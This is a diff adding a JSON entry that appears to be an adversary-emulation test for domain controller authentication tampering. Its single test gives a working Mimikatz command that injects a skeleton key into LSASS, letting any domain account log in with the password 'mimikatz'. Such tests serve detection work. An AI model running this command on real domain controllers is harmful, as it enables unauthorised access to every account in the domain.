@@ -1,0 +1,13 @@
+{
+  "ID": "T1556.001",
+  "Title": "Modify Authentication Process: Domain Controller Authentication",
+  "Description": "This technique covers tampering with domain controller authentication mechanisms, such as injecting a skeleton key into LSASS, to allow adversaries to authenticate as any domain user using a known password.",
+  "atomic_tests": [
+    {
+      "title": "Skeleton Key via Mimikatz",
+      "auto_generated_guid": "0ee8081f-e9a7-4a2e-a23f-68473023184f",
+      "description": "Injects a Skeleton Key into LSASS on a domain controller using Mimikatz, allowing any domain account to authenticate with the password 'mimikatz' until reboot.",
+      "command": "& \"#{mimikatz_path}\" \"privilege::debug\" \"misc::skeleton\" \"exit\"\n"
+    }
+  ]
+}
